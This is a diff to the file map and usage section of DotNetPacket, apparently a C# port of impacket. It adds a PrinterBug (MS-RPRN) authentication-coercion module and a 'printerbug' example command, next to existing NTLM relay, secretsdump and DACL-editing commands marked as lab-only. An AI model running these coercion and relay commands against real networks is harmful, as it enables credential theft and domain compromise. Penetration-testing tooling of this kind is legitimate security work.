@@ -115,6 +115,7 @@ src/
     Winreg.cs                      #   winreg remote registry (MS-RRP): OpenHKLM/GetVersion/OpenKey/QueryValue/EnumValue/EnumKey/QueryInfoKey (key metadata)/Close + write/save: CreateKey/SetValue/DeleteKey/DeleteValue/SaveKey (reg.py; SaveKey = secretsdump hive-grab)
     Tsch.cs                        #   Task Scheduler (MS-TSCH) SchRpcRegisterTask/Run/Delete/GetLastRunInfo + atexec task XML (same behaviour as impacket, deliberately divergent IOC constants; see WIRE_DIFF) (Windows-only)
     TschEnum.cs                    #   Task Scheduler (MS-TSCH) read/recon request builders: SchRpcEnumFolders (opnum 6) + SchRpcEnumTasks (7) + SchRpcRetrieveTask (2) — scheduled-task enumeration (the read cousin of atexec); request-side only, faithful to impacket (Windows-only)
+    Rprn.cs                        #   MS-RPRN (Print System Remote Protocol) PrinterBug coercion request builders: hRpcOpenPrinter (opnum 1) + hRpcOpenPrinterEx (69) + hRpcRemoteFindFirstPrinterChangeNotificationEx (65, the coercion trigger; pszLocalMachine UNC callback, RPC_V2_NOTIFY_OPTIONS) — faithful to impacket; lab/owner-authorised, request-side only
     Nrpc.cs                        #   netlogon (MS-NRPC) DsrGetDcNameEx (opnum 27) + DsrGetDcNameEx2 (opnum 34, account-aware) DC-locator (nltest-style domain recon)
     Mgmt.cs                        #   rpc_mgmt inq_if_ids (rpcdump: enumerate registered interfaces)
     Epm.cs                         #   endpoint mapper ept_map (resolve an interface to its TCP port)
@@ -393,6 +394,7 @@ dotnet run --project src/DotNetPacket.Examples -- mssql-winlogin <[domain/]user[
 dotnet run --project src/DotNetPacket.Examples -- dacledit <read|write|remove|backup|restore> <target> <target> [principal] [rights] [ace-type] [file]   # dacledit: read/edit an object's DACL (lab)
 dotnet run --project src/DotNetPacket.Examples -- owneredit <read|write> <target> <target> [new-owner]   # owneredit: read/set an object's owner (lab)
 dotnet run --project src/DotNetPacket.Examples -- rbcd <read|write|remove|flush> <target> <delegate-to> [delegate-from]   # rbcd: msDS-AllowedToActOnBehalfOfOtherIdentity (lab)
+dotnet run --project src/DotNetPacket.Examples -- printerbug <target> <listener-unc>   # MS-RPRN PrinterBug: build OpenPrinter + RemoteFindFirstPrinterChangeNotificationEx coercion requests (coerces TARGET to auth to LISTENER; lab/owner-authorised)
 dotnet run --project src/DotNetPacket.Examples -- ntlmrelayx <target-host> [listen-port] [victim-user victim-pass [domain]]   # ntlmrelayx: SMB->SMB NTLM relay core (lab, owner-authorised)
 dotnet run --project src/DotNetPacket.Examples -- ntlmrelayx-http <target-host> [listen-port] [victim-user victim-pass [domain]]   # ntlmrelayx: HTTP->SMB NTLM relay (lab, owner-authorised)
 dotnet run --project src/DotNetPacket.Examples -- ntlmrelayx-ldap <dc-host> <listen-port> <victim-user> <victim-pass> <domain-fqdn>   # ntlmrelayx: SMB->LDAP relay / ldapattack (lab, owner-authorised)
